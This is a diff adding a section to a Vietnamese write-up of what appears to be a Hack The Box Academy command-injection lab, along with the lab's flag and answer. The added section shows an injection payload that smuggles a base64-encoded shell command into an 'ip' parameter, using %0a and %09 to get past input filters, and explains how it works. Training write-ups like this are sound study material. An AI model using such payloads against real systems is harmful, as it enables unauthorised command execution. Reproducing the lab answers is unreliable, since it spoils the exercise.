@@ -115,7 +115,23 @@ Như vậy ta thấy file `index.php` nặng 1613 bytes
 
 > **Đáp án:** `HTB{b451c_f1l73r5_w0n7_570p_m3}`
 
+---
 
+### Q8: Find the output of the following command using one of the techniques you learned in this section: find /usr/share/ | grep root | grep mysql | tail -n 1
+
+Đầu tiên mình sẽ thử chuyển chuỗi `find /usr/share/ | grep root | grep mysql | tail -n 1` sang mã `base64`, mình sẽ dùng công cụ `String to Base64 Converter` trên google
+
+![frontend](./images/pic12.jpg)
+
+Ta đã có mã `Base64` của chuỗi trên là: `ZmluZCAvdXNyL3NoYXJlLyB8IGdyZXAgcm9vdCB8IGdyZXAgbXlzcWwgfCB0YWlsIC1uIDEK`  
+Tiếp đến, ở tab `Repeater` của Burp suite, mình sẽ chèn lệnh: `ip=127.0.0.1%0abash<<<$(base64%09-d<<<ZmluZCAvdXNyL3NoYXJlLyB8IGdyZXAgcm9vdCB8IGdyZXAgbXlzcWwgfCB0YWlsIC1uIDEK
+)`  
+ở đây, câu lệnh ban đầu sẽ giải mã các `URL encode` như dấu `%0a` thành phím xuống dòng và `%09` thành phím tab  
+Tiếp đến, giải mã `Base64` ra như theo đề bài yêu cầu, toán tử `<<<` dùng để truyền lệnh vào bash rồi thực thi lấy đáp án
+
+![frontend](./images/pic13.jpg)
+
+> **Đáp án:** `/usr/share/mysql/debian_create_root_user.sql`
 
 
 
